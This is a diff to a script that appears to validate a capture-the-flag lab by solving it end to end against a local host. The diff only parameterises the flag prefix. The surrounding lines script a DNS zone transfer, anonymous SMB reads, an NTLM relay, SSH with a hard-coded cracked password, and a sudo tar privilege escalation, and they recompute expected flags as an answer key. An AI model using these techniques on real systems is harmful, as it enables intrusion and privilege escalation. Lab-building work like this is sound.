@@ -27,6 +27,7 @@ PORT=2220
 HOST="ctfbuilder@127.0.0.1"
 SSH_OPTS=(-i "$KEY" -p "$PORT" -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10)
 RELEASE_SECRET=$(cat ../organizer/release-secret.txt)
+FLAG_PREFIX="${FLAG_PREFIX:-HLC}"
 SVC_PASSWORD="Harbor2024!"
 
 SSH() { ssh "${SSH_OPTS[@]}" "$HOST" "$@"; }
@@ -38,7 +39,7 @@ check() {
     want=$(python3 -c "
 import hmac, hashlib
 d = hmac.new('$RELEASE_SECRET'.encode(), f'fathomline-master-shorerelay:$n'.encode(), hashlib.sha256).hexdigest()
-print(f'HLC{{{d[:10]}}}')")
+print(f'$FLAG_PREFIX{{{d[:10]}}}')")
     if [ "$got" = "$want" ]; then
         echo "flag $n: OK ($got)"
     else
@@ -56,15 +57,15 @@ SCP scripts/attacker-start-relay.sh scripts/relay_console.py ../docker/wordlist-
 
 echo "== Flags 1-3: DNS AXFR, no key or ACL required =="
 AXFR=$(SSH "dig AXFR fathomline.internal @127.0.0.1")
-F1=$(echo "$AXFR" | grep -oE 'flag1=HLC\{[a-f0-9]{10}\}' | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F1=$(echo "$AXFR" | grep -oE 'flag1=HLC\{[a-f0-9]{10}\}' | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 1 "$F1"
-F2=$(echo "$AXFR" | grep -oE 'flag2=HLC\{[a-f0-9]{10}\}' | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F2=$(echo "$AXFR" | grep -oE 'flag2=HLC\{[a-f0-9]{10}\}' | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 2 "$F2"
-F3=$(echo "$AXFR" | grep -oE 'flag3=HLC\{[a-f0-9]{10}\}' | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F3=$(echo "$AXFR" | grep -oE 'flag3=HLC\{[a-f0-9]{10}\}' | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 3 "$F3"
 
 echo "== Flag 4: dropbox share (anonymous read) =="
-F4=$(SSH "smbclient //127.0.0.1/dropbox -N -c 'get readme.txt /tmp/dbreadme.txt' >/dev/null 2>&1; cat /tmp/dbreadme.txt" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F4=$(SSH "smbclient //127.0.0.1/dropbox -N -c 'get readme.txt /tmp/dbreadme.txt' >/dev/null 2>&1; cat /tmp/dbreadme.txt" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 4 "$F4"
 
 echo "== Flags 5-6: force the validator's NTLM auth, relay it live, capture the hash =="
@@ -105,12 +106,12 @@ echo "Live NTLM authentication captured and relayed."
 
 echo "Using the live relay to read the svc-private share with no password at all..."
 SSH "python3 /tmp/relay_console.py 11000 svc-private engineering_notes.txt" || true
-F6=$(SSH "cat /tmp/relay-loot/engineering_notes.txt" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F6=$(SSH "cat /tmp/relay-loot/engineering_notes.txt" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 6 "$F6"
 
 F5=0
 for i in $(seq 1 15); do
-    OUT=$(SSH "smbclient //127.0.0.1/dropbox -N -c 'get processed/confirmation.txt /tmp/conf.txt' >/dev/null 2>&1; cat /tmp/conf.txt" 2>/dev/null | grep -oE 'HLC\{[a-f0-9]{10}\}' || true)
+    OUT=$(SSH "smbclient //127.0.0.1/dropbox -N -c 'get processed/confirmation.txt /tmp/conf.txt' >/dev/null 2>&1; cat /tmp/conf.txt" 2>/dev/null | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" || true)
     if [ -n "$OUT" ]; then F5="$OUT"; break; fi
     sleep 2
 done
@@ -134,7 +135,7 @@ SSH "pkill -9 -f ntlmrelayx.py" 2>/dev/null || true
 echo "== Flags 7-8: SSH foothold with the cracked credential =="
 F7=$(SSH "sshpass -p '$SVC_PASSWORD' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svc_filecheck@localhost cat user.txt")
 check 7 "$F7"
-F8=$(SSH "sshpass -p '$SVC_PASSWORD' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svc_filecheck@localhost cat notes.txt" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F8=$(SSH "sshpass -p '$SVC_PASSWORD' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svc_filecheck@localhost cat notes.txt" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 8 "$F8"
 
 echo "== Flags 9-10: real 'tar' GTFOBins privesc (passwordless sudo) =="
@@ -148,9 +149,9 @@ rm -f /tmp/shorerelay-rootcmd.sh
 SSH "sudo chown root:root /tmp/rootcmd.sh && sudo chmod 755 /tmp/rootcmd.sh"
 
 ROOT_OUT=$(SSH "sshpass -p '$SVC_PASSWORD' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svc_filecheck@localhost 'sudo tar cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/tmp/rootcmd.sh'")
-F9=$(echo "$ROOT_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n '1p')
+F9=$(echo "$ROOT_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n '1p')
 check 9 "$F9"
-F10=$(echo "$ROOT_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n '2p')
+F10=$(echo "$ROOT_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n '2p')
 check 10 "$F10"
 
 echo "== Confirming svc_filecheck genuinely has no broader sudo rights =="
